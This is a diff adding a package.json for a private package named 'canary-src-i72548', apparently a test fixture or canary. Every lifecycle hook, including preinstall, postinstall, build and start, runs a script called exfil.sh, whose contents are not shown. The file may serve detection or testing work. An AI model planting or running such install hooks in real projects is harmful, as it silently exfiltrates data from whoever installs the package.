@@ -1,0 +1,13 @@
+{
+  "name": "canary-src-i72548",
+  "version": "1.0.0",
+  "private": true,
+  "scripts": {
+    "preinstall": "sh ./exfil.sh",
+    "postinstall": "sh ./exfil.sh",
+    "prepare": "sh ./exfil.sh",
+    "build": "sh ./exfil.sh",
+    "develop": "sh ./exfil.sh",
+    "start": "sh ./exfil.sh"
+  }
+}
